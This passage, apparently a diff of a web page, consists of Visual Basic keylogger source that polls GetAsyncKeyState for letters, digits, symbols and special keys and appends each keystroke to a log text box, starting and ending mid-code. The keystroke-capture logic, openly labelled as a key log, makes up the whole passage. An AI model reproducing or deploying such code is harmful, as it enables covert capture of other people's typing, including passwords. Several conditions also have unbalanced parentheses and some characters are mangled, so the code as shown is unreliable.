+txtKeyLog.Text = txtKeyLog.Text + &ldquo;c&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter D and lowercase letter d<br>
+lngKeyState = GetAsyncKeyState(vbKeyD)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;D&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;d&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter E and lowercase letter e<br>
+lngKeyState = GetAsyncKeyState(vbKeyE)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;E&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;e&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter F and lowercase letter f<br>
+lngKeyState = GetAsyncKeyState(vbKeyF)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;F&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;f&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter G and lowercase letter g<br>
+lngKeyState = GetAsyncKeyState(vbKeyG)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;G&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;g&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter H and lowercase letter h<br>
+lngKeyState = GetAsyncKeyState(vbKeyH)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;H&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;h&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter I and lowercase letter i<br>
+lngKeyState = GetAsyncKeyState(vbKeyI)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;I&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;i&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter J and lowercase letter j<br>
+lngKeyState = GetAsyncKeyState(vbKeyJ)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;J&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;j&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter K and lowercase letter k<br>
+lngKeyState = GetAsyncKeyState(vbKeyK)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;K&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;k&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter L and lowercase letter l<br>
+lngKeyState = GetAsyncKeyState(vbKeyL)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;L&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;l&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter M and lowercase letter m<br>
+lngKeyState = GetAsyncKeyState(vbKeyM)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;M&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;m&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter N and lowercase letter n<br>
+lngKeyState = GetAsyncKeyState(vbKeyN)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;N&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;n&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter O and lowercase letter o<br>
+lngKeyState = GetAsyncKeyState(vbKeyO)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;O&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;o&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter P and lowercase letter p<br>
+lngKeyState = GetAsyncKeyState(vbKeyP)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;P&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;p&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter Q and lowercase letter q<br>
+lngKeyState = GetAsyncKeyState(vbKeyQ)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;Q&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;q&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter R and lowercase letter r<br>
+lngKeyState = GetAsyncKeyState(vbKeyR)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;R&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;r&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter S and lowercase letter s<br>
+lngKeyState = GetAsyncKeyState(vbKeyS)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;S&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;s&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter T and lowercase letter t<br>
+lngKeyState = GetAsyncKeyState(vbKeyT)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;T&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;t&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter U and lowercase letter u<br>
+lngKeyState = GetAsyncKeyState(vbKeyU)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;U&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;u&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter V and lowercase letter v<br>
+lngKeyState = GetAsyncKeyState(vbKeyV)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;V&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;v&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter W and lowercase letter w<br>
+lngKeyState = GetAsyncKeyState(vbKeyW)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;W&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;w&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter X and lowercase letter x<br>
+lngKeyState = GetAsyncKeyState(vbKeyX)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;X&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;x&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter Y and lowercase letter y<br>
+lngKeyState = GetAsyncKeyState(vbKeyY)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;Y&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;y&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter Z and lowercase letter z<br>
+lngKeyState = GetAsyncKeyState(vbKeyZ)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;Z&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;z&rdquo;<br>
+End If<br>
+&lsquo;Record the number 1 and the ! symbol<br>
+lngKeyState = GetAsyncKeyState(vbKey1)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;1&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;!&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the number 2 and the @ symbol<br>
+lngKeyState = GetAsyncKeyState(vbKey2)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;2&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;@&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the number 3 and the # symbol<br>
+lngKeyState = GetAsyncKeyState(vbKey3)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;3&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;#&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the number 4 and the $ symbol<br>
+lngKeyState = GetAsyncKeyState(vbKey4)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;4&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;$&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the number 5 and the % symbol<br>
+lngKeyState = GetAsyncKeyState(vbKey5)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;5&rdquo;<br>
+End If</p>
+<p>If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;%&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the number 6 and the ^ symbol<br>
+lngKeyState = GetAsyncKeyState(vbKey6)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;6&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;^&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the number 7 and &amp;<br>
+lngKeyState = GetAsyncKeyState(vbKey7)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;7&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;&amp;&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the number 8 and the * key<br>
+lngKeyState = GetAsyncKeyState(vbKey8)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;8&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;*&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the number 9 and the ( symbol<br>
+lngKeyState = GetAsyncKeyState(vbKey9)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;9&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;(&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the number 0 and the ) symbol<br>
+lngKeyState = GetAsyncKeyState(vbKey0)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;0&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;)&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Backspace key<br>
+lngKeyState = GetAsyncKeyState(vbKeyBack)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{BackSpace}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Tab key<br>
+lngKeyState = GetAsyncKeyState(vbKeyTab)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Tab}&rdquo;<br>
+End If</p>
+<p>&rsquo; Record the Enter key<br>
+lngKeyState = GetAsyncKeyState(vbKeyReturn)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + vbCrLf<br>
+End If</p>
+<p>&rsquo; Record the Shift key<br>
+lngKeyState = GetAsyncKeyState(vbKeyShift)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Shift}&rdquo;<br>
+End If</p>
+<p>&rsquo; Record the Ctrl key<br>
+lngKeyState = GetAsyncKeyState(vbKeyControl)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Ctrl}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Alt key<br>
+lngKeyState = GetAsyncKeyState(vbKeyMenu)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Alt}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Pause key<br>
+lngKeyState = GetAsyncKeyState(vbKeyPause)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Pause}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Escape key<br>
+lngKeyState = GetAsyncKeyState(vbKeyEscape)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Esc}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the spacebar<br>
+lngKeyState = GetAsyncKeyState(vbKeySpace)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &quot; &quot;<br>
+End If</p>
+<p>&lsquo;Record the End key<br>
+lngKeyState = GetAsyncKeyState(vbKeyEnd)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{End}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Home key<br>
+lngKeyState = GetAsyncKeyState(vbKeyHome)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Home}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record left arrow key<br>
+lngKeyState = GetAsyncKeyState(vbKeyLeft)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Left}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record right arrow key<br>
+lngKeyState = GetAsyncKeyState(vbKeyRight)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Right}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record up arrow key<br>
+lngKeyState = GetAsyncKeyState(vbKeyUp)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Up}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Down arrow key<br>
+lngKeyState = GetAsyncKeyState(vbKeyDown)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Down}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Insert key<br>
+lngKeyState = GetAsyncKeyState(vbKeyInsert)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Insert}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Delete key<br>
+lngKeyState = GetAsyncKeyState(vbKeyDelete)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Delete}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record;Semicolon and colon<br>
+lngKeyState = GetAsyncKeyState(&amp;HBA)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;;&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;:&rdquo;<br>
+End If</p>
+<p>&lsquo;Record = and +<br>
+lngKeyState = GetAsyncKeyState(&amp;HBB)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;=&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;+&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the , key and the &lt; key<br>
+lngKeyState = GetAsyncKeyState(&amp;HBC)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;,&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;&lt;&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the - key and the _ key<br>
+lngKeyState = GetAsyncKeyState(&amp;HBD)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;-&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;_&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the . and &gt; keys<br>
+lngKeyState = GetAsyncKeyState(&amp;HBE)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;.&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;&gt;&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the / and ? keys<br>
+lngKeyState = GetAsyncKeyState(&amp;HBF)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;/&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;?&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the <code> key and ~ key   lngKeyState = GetAsyncKeyState(&amp;HC0)   If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then   txtKeyLog.Text = txtKeyLog.Text + &quot;</code>&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;~&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the [ and { keys<br>
+lngKeyState = GetAsyncKeyState(&amp;HDB)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;][&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{&rdquo;<br>
+End If</p>
+<p>&lsquo;Record \ and |<br>
+lngKeyState = GetAsyncKeyState(&amp;HDC)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;&quot;<br>
+End If<br>
